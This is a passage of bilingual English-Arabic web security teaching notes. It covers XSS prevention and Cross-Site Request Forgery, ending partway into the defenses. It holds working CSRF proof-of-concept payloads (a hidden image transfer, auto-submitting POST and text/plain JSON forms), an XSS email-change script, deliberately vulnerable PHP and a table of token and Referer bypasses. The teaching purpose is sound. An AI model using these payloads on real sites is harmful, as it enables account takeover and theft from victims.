+<pre class="language-html"><code class="language-html is-loaded"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>script</span><span class="token punctuation">&gt;</span></span><span class="token script"><span class="token language-javascript">
+<span class="token function">fetch</span><span class="token punctuation">(</span><span class="token string">'/account/change-email'</span><span class="token punctuation">,</span> <span class="token punctuation">{</span>
+  <span class="token literal-property property">method</span><span class="token operator">:</span> <span class="token string">'POST'</span><span class="token punctuation">,</span>
+  <span class="token literal-property property">headers</span><span class="token operator">:</span> <span class="token punctuation">{</span><span class="token string-property property">'Content-Type'</span><span class="token operator">:</span> <span class="token string">'application/x-www-form-urlencoded'</span><span class="token punctuation">}</span><span class="token punctuation">,</span>
+  <span class="token literal-property property">body</span><span class="token operator">:</span> <span class="token string">'email=attacker@evil.lab'</span>
+<span class="token punctuation">}</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+</span></span><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>script</span><span class="token punctuation">&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<h3 data-heading="Step 4 — Other impacts" dir="auto">Step 4 — Other impacts</h3>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>What it does</th>
+<th>بيعمل إيه</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Keylogging</strong></td>
+<td>Captures typed keys (<code>onkeypress</code>)</td>
+<td>يسجل اللي الضحية بتكتبه</td>
+</tr>
+<tr>
+<td><strong>Phishing form</strong></td>
+<td>Injects fake login form into the real page</td>
+<td>فورم Login مزيف جوه الموقع الأصلي</td>
+</tr>
+<tr>
+<td><strong>Redirect</strong></td>
+<td><code>location='https://evil.lab'</code></td>
+<td>يحول الضحية لموقع تاني</td>
+</tr>
+<tr>
+<td><strong>Defacement</strong></td>
+<td>Rewrites the page content</td>
+<td>يغير شكل الصفحة</td>
+</tr>
+</tbody>
+</table></div>
+<h3 data-heading="Lab practice" dir="auto">Lab practice</h3>
+<ol>
+<li dir="auto"><strong>DVWA</strong> → XSS (Reflected) &amp; XSS (Stored) at Low → Medium → High security levels</li>
+<li dir="auto"><strong>PortSwigger Web Security Academy</strong> → Cross-site scripting labs (free)</li>
+<li dir="auto"><strong>OWASP Juice Shop</strong> → DOM XSS / Reflected XSS challenges</li>
+</ol>
+<hr>
+<h2 data-heading="A8- Prevention &amp; Mitigation" dir="auto">A8- Prevention &amp; Mitigation</h2>
+<blockquote dir="auto">
+<p><strong>Golden rule:</strong> <em>Treat all data as untrusted. Validate on input, <strong>encode on output</strong>.</em><br>
+<strong>القاعدة الذهبية:</strong> اعتبر أي داتا جاية من المستخدم <strong>غير موثوقة</strong>. اعمل Validation عند الدخول، و<strong>Encoding عند العرض</strong>.</p>
+</blockquote>
+<h3 data-heading="1) Output Encoding (the primary defense)" dir="auto">1) Output Encoding (the primary defense)</h3>
+<p dir="auto">Convert dangerous characters into harmless entities <strong>according to the context</strong> where the data is placed.</p>
+<p dir="auto">حوّل الرموز الخطرة لـ entities آمنة <strong>حسب مكان ما الداتا هتتحط</strong>.</p>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Context</th>
+<th>Encoding to use</th>
+<th>Example</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>HTML body</td>
+<td><strong>HTML entity encode</strong></td>
+<td><code>&lt;</code> → <code>&amp;lt;</code> , <code>&gt;</code> → <code>&amp;gt;</code> , <code>"</code> → <code>&amp;quot;</code></td>
+</tr>
+<tr>
+<td>HTML attribute</td>
+<td>HTML-encode <strong>+ always quote</strong> the attribute</td>
+<td><code>value="&lt;?= e($x) ?&gt;"</code></td>
+</tr>
+<tr>
+<td>JavaScript</td>
+<td><strong>JS-escape</strong> (<code>\xHH</code>) / never concatenate into JS</td>
+<td>use <code>JSON.stringify</code></td>
+</tr>
+<tr>
+<td>URL</td>
+<td><strong>URL-encode</strong> (<code>%XX</code>) + allow-list schemes</td>
+<td>block <code>javascript:</code></td>
+</tr>
+<tr>
+<td>CSS</td>
+<td>CSS-escape</td>
+<td>avoid user input in CSS</td>
+</tr>
+</tbody>
+</table></div>
+<pre class="language-php"><code class="language-php is-loaded"><span class="token comment">// PHP</span>
+<span class="token keyword">echo</span> <span class="token function">htmlspecialchars</span><span class="token punctuation">(</span><span class="token variable">$q</span><span class="token punctuation">,</span> <span class="token class-name">ENT_QUOTES</span> <span class="token operator">|</span> <span class="token class-name">ENT_SUBSTITUTE</span><span class="token punctuation">,</span> <span class="token string single-quoted-string">'UTF-8'</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<pre class="language-javascript"><code class="language-javascript is-loaded"><span class="token comment">// Safe DOM writing: textContent instead of innerHTML</span>
+el<span class="token punctuation">.</span><span class="token property-access">textContent</span> <span class="token operator">=</span> userInput<span class="token punctuation">;</span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<h3 data-heading="2) Use safe frameworks / templating engines" dir="auto">2) Use safe frameworks / templating engines</h3>
+<p dir="auto">React, Angular, Vue, Django, Jinja2, Twig <strong>auto-escape by default</strong>. The danger comes when you <strong>opt out</strong>: <code>dangerouslySetInnerHTML</code>, <code>v-html</code>, <code>|safe</code>, <code>{!! !!}</code>, <code>innerHTML</code>.</p>
+<p dir="auto">الفريمورك الحديثة بتعمل Escaping أوتوماتيك. الخطر لما تقفله بإيدك: <code>dangerouslySetInnerHTML</code>, <code>v-html</code>, <code>|safe</code>, <code>innerHTML</code>.</p>
+<h3 data-heading="3) Input validation (defense in depth, not the main fix)" dir="auto">3) Input validation (defense in depth, not the main fix)</h3>
+<p dir="auto">Use <strong>allow-lists</strong> (e.g., "only letters and digits" for a username). Don't rely on blacklists such as "remove the word <code>script</code>" — they are easily bypassed.</p>
+<p dir="auto">استخدم <strong>Allow-list</strong> (مسموح بس حروف وأرقام مثلاً) وماتعتمدش على Blacklist زي "امسح كلمة script" لأنها بتتخطى بسهولة (<code>&lt;ScRiPt&gt;</code>, <code>&lt;img onerror&gt;</code>...).</p>
+<h3 data-heading="4) Content Security Policy (CSP)" dir="auto">4) Content Security Policy (CSP)</h3>
+<p dir="auto">A response header that tells the browser <strong>which sources of script are allowed</strong>. Even if an injection happens, inline/unknown scripts are blocked.</p>
+<p dir="auto">Header بيحدد للمتصفح <strong>مصادر الـ scripts المسموحة</strong>. حتى لو حصل Injection، الـ inline scripts بتتمنع.</p>
+<pre class="language-http"><code class="language-http is-loaded"><span class="token header"><span class="token header-name keyword">Content-Security-Policy</span><span class="token punctuation">:</span> <span class="token header-value csp languages-csp"><span class="token directive property">default-src</span> <span class="token keyword safe">'self'</span><span class="token punctuation">;</span> <span class="token directive property">script-src</span> <span class="token keyword safe">'self'</span> <span class="token nonce number">'nonce-r4nd0m'</span><span class="token punctuation">;</span> <span class="token directive property">object-src</span> <span class="token none keyword">'none'</span><span class="token punctuation">;</span> <span class="token directive property">base-uri</span> <span class="token none keyword">'none'</span></span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<h3 data-heading="5) Cookie flags" dir="auto">5) Cookie flags</h3>
+<ul>
+<li dir="auto"><code>HttpOnly</code> → JS can't read the session cookie</li>
+<li dir="auto"><code>Secure</code> → HTTPS only</li>
+<li dir="auto"><code>SameSite=Lax/Strict</code></li>
+</ul>
+<h3 data-heading="6) Sanitize HTML when you must allow it" dir="auto">6) Sanitize HTML when you must allow it</h3>
+<p dir="auto">If users may submit rich text (blog, editor), use a proven sanitizer such as <strong>DOMPurify</strong> (client) or <strong>OWASP Java HTML Sanitizer / Bleach</strong> (server). <strong>Never write your own regex.</strong></p>
+<p dir="auto">لو لازم تسمح بـ HTML (محرر نصوص مثلاً) استخدم مكتبة جاهزة زي <strong>DOMPurify</strong>. <strong>ماتكتبش Regex بنفسك أبداً.</strong></p>
+<h3 data-heading="Defense summary" dir="auto">Defense summary</h3>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Layer</th>
+<th>Control</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Primary</strong></td>
+<td>Context-aware <strong>output encoding</strong></td>
+</tr>
+<tr>
+<td><strong>Frameworks</strong></td>
+<td>Auto-escaping templates, avoid <code>innerHTML</code></td>
+</tr>
+<tr>
+<td><strong>Browser</strong></td>
+<td><strong>CSP</strong>, <code>HttpOnly</code>, <code>Secure</code>, <code>SameSite</code></td>
+</tr>
+<tr>
+<td><strong>Input</strong></td>
+<td>Allow-list validation, length limits</td>
+</tr>
+<tr>
+<td><strong>Rich text</strong></td>
+<td>DOMPurify / trusted sanitizer</td>
+</tr>
+<tr>
+<td><strong>Testing</strong></td>
+<td>Code review + DAST/SAST + pentest</td>
+</tr>
+</tbody>
+</table></div>
+<hr>
+<hr>
+<h1 data-heading="Part B — Cross-Site Request Forgery (CSRF)" dir="auto">Part B — Cross-Site Request Forgery (CSRF)</h1>
+<h2 data-heading="B1- What is CSRF? (Quick Concept)" dir="auto">B1- What is CSRF? (Quick Concept)</h2>
+<p dir="auto"><strong>Cross-Site Request Forgery (CSRF)</strong>, also called <em>Session Riding</em> or <em>One-Click Attack</em>, tricks a <strong>logged-in victim's browser</strong> into sending an <strong>unwanted state-changing request</strong> to a site where they are authenticated. The server cannot tell the difference between a request the user <strong>intended</strong> and one that was <strong>forged</strong> by an attacker, because the browser attaches the user's cookies <strong>automatically</strong>.</p>
+<p dir="auto">ثغرة <strong>CSRF</strong> بتخدع متصفح المستخدم (وهو عامل Login) إنه يبعت <strong>request مش هو اللي عايزه</strong> للموقع. السيرفر مش بيعرف يفرق بين request المستخدم الحقيقي والـ request المزيف، لأن المتصفح بيبعت الكوكيز <strong>أوتوماتيك</strong>.</p>
+<blockquote dir="auto">
+<p><strong>Analogy:</strong> Imagine your bank signs any paper that arrives with <em>your</em> stamp on it. A stranger tricks you into pressing your stamp on <em>their</em> paper. The bank can't tell you didn't mean it.<br>
+<strong>تشبيه:</strong> البنك بينفذ أي ورقة عليها <strong>ختمك</strong>. واحد خدعك وخلاك تختم ورقته. البنك مش هيعرف إنك ماقصدتش.</p>
+</blockquote>
+<p dir="auto"><strong>XSS vs CSRF in one line:</strong></p>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th align="left">Point</th>
+<th align="left">XSS</th>
+<th align="left">CSRF</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td align="left"><strong>Abuses</strong></td>
+<td align="left">The user's trust in the site</td>
+<td align="left">The site's trust in the user's browser</td>
+</tr>
+<tr>
+<td align="left"><strong>Attacker runs code in</strong></td>
+<td align="left">Victim's browser, on the target origin</td>
+<td align="left">Attacker's own page (different origin)</td>
+</tr>
+<tr>
+<td align="left"><strong>Can read responses?</strong></td>
+<td align="left">Yes</td>
+<td align="left">No (blind) — can only cause actions</td>
+</tr>
+<tr>
+<td align="left"><strong>بالعربي</strong></td>
+<td align="left">بيستغل ثقة المستخدم في الموقع</td>
+<td align="left">بيستغل ثقة الموقع في متصفح المستخدم</td>
+</tr>
+</tbody>
+</table></div>
+<hr>
+<h2 data-heading="B2- CSRF in Depth" dir="auto">B2- CSRF in Depth</h2>
+<h3 data-heading="Why does it happen?" dir="auto">Why does it happen?</h3>
+<p dir="auto">CSRF exists because of <strong>three conditions</strong> that must all be true:</p>
+<ol>
+<li dir="auto"><strong>A relevant action exists</strong> — something worth forging (change email/password, transfer money, add admin).</li>
+<li dir="auto"><strong>Authentication relies only on cookies</strong> — the browser attaches them <strong>automatically</strong> to any request to that domain, even if the request was triggered from another site.</li>
+<li dir="auto"><strong>No unpredictable request parameter</strong> — the attacker can build the whole request because <strong>all parameters are known/guessable</strong> (no secret CSRF token).</li>
+</ol>
+<p dir="auto">ال CSRF بتحصل لما تتحقق <strong>3 شروط</strong>: (1) فيه أكشن يستاهل التزوير (تغيير إيميل/باسورد/تحويل فلوس). (2) الموقع بيعتمد على <strong>الكوكيز بس</strong> في تحديد هوية المستخدم، والمتصفح بيبعتها أوتوماتيك حتى لو الطلب جاي من موقع تاني. (3) <strong>مفيش حاجة سرية</strong> في الـ request ما يقدرش المهاجم يخمنها (مفيش CSRF Token).</p>
+<h3 data-heading="Attack flow, step by step" dir="auto">Attack flow, step by step</h3>
+<ol>
+<li dir="auto">The victim <strong>logs in</strong> to <code>bank.lab</code> — the browser stores the session cookie.</li>
+<li dir="auto">In another tab (while still logged in), the victim <strong>visits the attacker's page</strong> (or opens an email/ad/forum post with the payload).</li>
+<li dir="auto">The attacker's page <strong>silently submits a request</strong> to <code>bank.lab</code>.</li>
+<li dir="auto">The browser <strong>automatically attaches</strong> the victim's session cookie.</li>
+<li dir="auto"><code>bank.lab</code> sees a valid session → <strong>executes the action</strong>.</li>
+<li dir="auto">The victim usually <strong>never notices</strong>.</li>
+</ol>
+<p dir="auto"><strong>الخطوات بالعربي:</strong> (1) الضحية تعمل Login على <code>bank.lab</code>. (2) وهي لسه Logged in تفتح صفحة المهاجم. (3) صفحة المهاجم تبعت request للبنك في الخلفية. (4) المتصفح يضيف الكوكي لوحده. (5) البنك يشوف Session صح فينفذ. (6) الضحية غالباً مش بتحس بحاجة.</p>
+<h3 data-heading="Vulnerable code example" dir="auto">Vulnerable code example</h3>
+<pre class="language-php"><code class="language-php is-loaded"><span class="token php language-php"><span class="token delimiter important">&lt;?php</span>
+<span class="token comment">// transfer.php — vulnerable</span>
+<span class="token function">session_start</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+<span class="token keyword">if</span> <span class="token punctuation">(</span><span class="token operator">!</span><span class="token keyword">isset</span><span class="token punctuation">(</span><span class="token global">$_SESSION</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'user'</span><span class="token punctuation">]</span><span class="token punctuation">)</span><span class="token punctuation">)</span> <span class="token keyword">die</span><span class="token punctuation">(</span><span class="token string double-quoted-string">"login first"</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+
+<span class="token comment">// Only checks the cookie/session. No CSRF token. Accepts GET!</span>
+<span class="token variable">$to</span>     <span class="token operator">=</span> <span class="token global">$_GET</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'to'</span><span class="token punctuation">]</span><span class="token punctuation">;</span>
+<span class="token variable">$amount</span> <span class="token operator">=</span> <span class="token global">$_GET</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'amount'</span><span class="token punctuation">]</span><span class="token punctuation">;</span>
+<span class="token function">transfer</span><span class="token punctuation">(</span><span class="token global">$_SESSION</span><span class="token punctuation">[</span><span class="token string single-quoted-string">'user'</span><span class="token punctuation">]</span><span class="token punctuation">,</span> <span class="token variable">$to</span><span class="token punctuation">,</span> <span class="token variable">$amount</span><span class="token punctuation">)</span><span class="token punctuation">;</span>
+<span class="token keyword">echo</span> <span class="token string double-quoted-string">"Done"</span><span class="token punctuation">;</span>
+<span class="token delimiter important">?&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<h3 data-heading="What makes an action &quot;CSRF-able&quot;?" dir="auto">What makes an action "CSRF-able"?</h3>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Factor</th>
+<th>Vulnerable</th>
+<th>Safer</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>HTTP method</strong></td>
+<td><code>GET</code> for state change</td>
+<td><code>POST/PUT/DELETE</code> (still needs token!)</td>
+</tr>
+<tr>
+<td><strong>Auth</strong></td>
+<td>Cookie only</td>
+<td>Cookie <strong>+ CSRF token</strong></td>
+</tr>
+<tr>
+<td><strong>Parameters</strong></td>
+<td>All predictable</td>
+<td>Includes unpredictable token / current password</td>
+</tr>
+<tr>
+<td><strong>Cookie SameSite</strong></td>
+<td><code>None</code> or not set (older browsers)</td>
+<td><code>Lax</code> / <code>Strict</code></td>
+</tr>
+<tr>
+<td><strong>Content-Type</strong></td>
+<td><code>application/x-www-form-urlencoded</code>, <code>multipart/form-data</code>, <code>text/plain</code></td>
+<td><code>application/json</code> (harder, needs CORS preflight)</td>
+</tr>
+</tbody>
+</table></div>
+<blockquote dir="auto">
+<p><strong>Important:</strong> Using POST instead of GET does <strong>NOT</strong> fix CSRF. An attacker can auto-submit a POST form easily.<br>
+<strong>مهم:</strong> تغيير GET لـ POST <strong>مش</strong> حل. المهاجم بيعمل فورم POST بيتبعت لوحده.</p>
+</blockquote>
+<h3 data-heading="Impact" dir="auto">Impact</h3>
+<ul>
+<li dir="auto">Change victim's <strong>email / password</strong> → full account takeover</li>
+<li dir="auto"><strong>Transfer funds</strong>, make purchases</li>
+<li dir="auto">Change settings, add attacker as admin (if the victim is an admin → <strong>full application compromise</strong>)</li>
+<li dir="auto">Limitation: attacker <strong>cannot read the response</strong> and the victim must be <strong>logged in</strong> and <strong>tricked into visiting</strong>.</li>
+</ul>
+<hr>
+<h2 data-heading="B3- How to Exploit CSRF (Lab Only)" dir="auto">B3- How to Exploit CSRF (Lab Only)</h2>
+<h3 data-heading="Step 0 — Find a candidate request" dir="auto">Step 0 — Find a candidate request</h3>
+<p dir="auto">Use <strong>Burp Suite</strong> (Proxy → HTTP history) while doing a sensitive action (e.g., "Change Email"). Check:</p>
+<ul>
+<li dir="auto">Is it <strong>state-changing</strong>?</li>
+<li dir="auto">Is there a <strong>CSRF token</strong> parameter? Is it validated?</li>
+<li dir="auto">Are there any headers like <code>Origin</code>/<code>Referer</code> checks?</li>
+<li dir="auto">What is the cookie's <code>SameSite</code> value?</li>
+</ul>
+<p dir="auto">شغّل <strong>Burp Suite</strong> ونفّذ أكشن حساس وراقب الـ request: هل بيغير حاجة؟ فيه CSRF token؟ بيتفحص؟ فيه فحص لـ Origin/Referer؟ والكوكي <code>SameSite</code> إيه؟</p>
+<h3 data-heading="Step 1 — Build the PoC" dir="auto">Step 1 — Build the PoC</h3>
+<p dir="auto"><strong>Case 1: GET request</strong></p>
+<pre class="language-html"><code class="language-html is-loaded"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>img</span> <span class="token attr-name">src</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>https://bank.lab/transfer?to=attacker&amp;amount=5000<span class="token punctuation">"</span></span> <span class="token attr-name">width</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>0<span class="token punctuation">"</span></span> <span class="token attr-name">height</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>0<span class="token punctuation">"</span></span><span class="token punctuation">&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<p dir="auto">مجرد ما الصفحة تتحمل، المتصفح يطلب "الصورة" وده في الحقيقة request التحويل.</p>
+<p dir="auto"><strong>Case 2: POST request (auto-submit form)</strong></p>
+<pre class="language-html"><code class="language-html is-loaded"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>html</span><span class="token punctuation">&gt;</span></span>
+  <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>body</span><span class="token punctuation">&gt;</span></span>
+    <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>form</span> <span class="token attr-name">id</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>csrf<span class="token punctuation">"</span></span> <span class="token attr-name">action</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>https://bank.lab/change-email<span class="token punctuation">"</span></span> <span class="token attr-name">method</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>POST<span class="token punctuation">"</span></span><span class="token punctuation">&gt;</span></span>
+      <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>input</span> <span class="token attr-name">type</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>hidden<span class="token punctuation">"</span></span> <span class="token attr-name">name</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>email<span class="token punctuation">"</span></span> <span class="token attr-name">value</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>attacker@evil.lab<span class="token punctuation">"</span></span><span class="token punctuation">&gt;</span></span>
+    <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>form</span><span class="token punctuation">&gt;</span></span>
+    <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>script</span><span class="token punctuation">&gt;</span></span><span class="token script"><span class="token language-javascript"><span class="token dom variable">document</span><span class="token punctuation">.</span><span class="token method function property-access">getElementById</span><span class="token punctuation">(</span><span class="token string">'csrf'</span><span class="token punctuation">)</span><span class="token punctuation">.</span><span class="token method function property-access">submit</span><span class="token punctuation">(</span><span class="token punctuation">)</span><span class="token punctuation">;</span></span></span><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>script</span><span class="token punctuation">&gt;</span></span>
+  <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>body</span><span class="token punctuation">&gt;</span></span>
+<span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>html</span><span class="token punctuation">&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<p dir="auto">الفورم مخفي وبيتبعت أوتوماتيك أول ما الصفحة تفتح.</p>
+<p dir="auto"><strong>Case 3: JSON endpoint with weak Content-Type validation</strong></p>
+<pre class="language-html"><code class="language-html is-loaded"><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>form</span> <span class="token attr-name">action</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>https://api.lab/update<span class="token punctuation">"</span></span> <span class="token attr-name">method</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>POST<span class="token punctuation">"</span></span> <span class="token attr-name">enctype</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">"</span>text/plain<span class="token punctuation">"</span></span><span class="token punctuation">&gt;</span></span>
+  <span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>input</span> <span class="token attr-name">name</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">'</span>{"email":"attacker@evil.lab","pad":"<span class="token punctuation">'</span></span> <span class="token attr-name">value</span><span class="token attr-value"><span class="token punctuation attr-equals">=</span><span class="token punctuation">'</span><span class="token punctuation">"</span>}<span class="token punctuation">'</span></span><span class="token punctuation">&gt;</span></span>
+<span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>form</span><span class="token punctuation">&gt;</span></span>
+<span class="token tag"><span class="token tag"><span class="token punctuation">&lt;</span>script</span><span class="token punctuation">&gt;</span></span><span class="token script"><span class="token language-javascript"><span class="token dom variable">document</span><span class="token punctuation">.</span><span class="token property-access">forms</span><span class="token punctuation">[</span><span class="token number">0</span><span class="token punctuation">]</span><span class="token punctuation">.</span><span class="token method function property-access">submit</span><span class="token punctuation">(</span><span class="token punctuation">)</span></span></span><span class="token tag"><span class="token tag"><span class="token punctuation">&lt;/</span>script</span><span class="token punctuation">&gt;</span></span>
+</code><button class="copy-code-button"><svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="svg-icon lucide-copy"><rect x="8" y="8" width="14" height="14" rx="2" ry="2"></rect><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"></path></svg></button></pre>
+<p dir="auto">الفورم بيبعت <code>text/plain</code>، والـ Backend لو بيقبله ويحلله كـ JSON من غير ما يتأكد من الـ Content-Type الهجوم بينجح.</p>
+<blockquote dir="auto">
+<p>Tip: Burp Suite Professional can auto-generate this via <strong>Right click → Engagement tools → Generate CSRF PoC</strong>.</p>
+</blockquote>
+<h3 data-heading="Step 2 — Deliver" dir="auto">Step 2 — Deliver</h3>
+<p dir="auto">Host the PoC page on your lab server and make the (lab) victim open it while logged in. In real attacks: phishing email, malicious ad, link on a forum, or <strong>via a Stored XSS</strong> on the same site.</p>
+<p dir="auto">ارفع صفحة الـ PoC على سيرفر الـ Lab واخلي الضحية (في الـ Lab) تفتحها وهي Logged in.</p>
+<h3 data-heading="Step 3 — Verify" dir="auto">Step 3 — Verify</h3>
+<p dir="auto">Check that the state changed (email changed, balance reduced...).</p>
+<h3 data-heading="Common weak protections &amp; bypasses (educational)" dir="auto">Common weak protections &amp; bypasses (educational)</h3>
+<div class="jelly-table-scroll"><table>
+<thead>
+<tr>
+<th>Weak defense</th>
+<th>Why it fails</th>
+<th>الشرح</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Token not validated</strong> when the parameter is <em>removed</em></td>
+<td>App only checks token <strong>if present</strong></td>
+<td>احذف الـ token من الـ request خالص</td>
+</tr>
+<tr>
+<td><strong>Token tied to wrong session</strong></td>
+<td>Any valid token (from attacker's own account) is accepted</td>
+<td>استخدم token من حسابك أنت</td>
+</tr>
+<tr>
+<td><strong>Method switching</strong></td>
+<td>CSRF checked on POST only; GET works too</td>
+<td>غيّر POST لـ GET</td>
+</tr>
+<tr>
+<td><strong>Token only in cookie</strong> (double submit done wrong)</td>
+<td>Attacker who can set a cookie (via subdomain/XSS) sets both</td>
+<td>لو تقدر تزرع كوكي تقدر تطابق الاتنين</td>
+</tr>
+<tr>
+<td><strong>Referer check "if present"</strong></td>
+<td>Strip Referer using <code>&lt;meta name="referrer" content="never"&gt;</code></td>
+<td>امنع إرسال الـ Referer</td>
+</tr>
+<tr>
+<td><strong>Weak Referer match</strong> (<code>contains("bank.lab")</code>)</td>
+<td><code>https://evil.lab/?bank.lab</code> passes</td>
+<td>الفحص بالـ contains بيتخطى</td>
+</tr>
+<tr>
+<td><strong>SameSite=Lax bypass</strong></td>
+<td>Top-level <code>GET</code> navigation still sends cookie; also the 2-minute "Lax+POST" window on cookies without explicit SameSite</td>
+<td>الـ GET الـ top-level بيبعت الكوكي</td>
+</tr>
+<tr>
+<td><strong>Same-site attacker</strong></td>
+<td>XSS/Takeover on a sibling subdomain is "same-site"</td>
+<td>subdomain تانية تابعة للأتاك</td>
+</tr>
+</tbody>
+</table></div>
+<h3 data-heading="Lab practice" dir="auto">Lab practice</h3>
+<ol>
+<li dir="auto"><strong>PortSwigger Web Security Academy</strong> → CSRF labs (no defenses → token bypasses → SameSite bypasses)</li>
+<li dir="auto"><strong>DVWA</strong> → CSRF module (Low → High)</li>
+<li dir="auto"><strong>bWAPP</strong>, <strong>OWASP WebGoat</strong></li>
+</ol>
+<hr>
+<h2 data-heading="B4- Prevention &amp; Filtering" dir="auto">B4- Prevention &amp; Filtering</h2>
+<h3 data-heading="1) Anti-CSRF Tokens (Synchronizer Token Pattern) — **primary defense**" dir="auto">1) Anti-CSRF Tokens (Synchronizer Token Pattern) — <strong>primary defense</strong></h3>
+<p dir="auto">The server generates a <strong>random, unpredictable, per-session (or per-request) token</strong>, embeds it in every state-changing form, and <strong>verifies</strong> it on submission. An attacker's page can't read this token (Same-Origin Policy), so the forged request is rejected.</p>
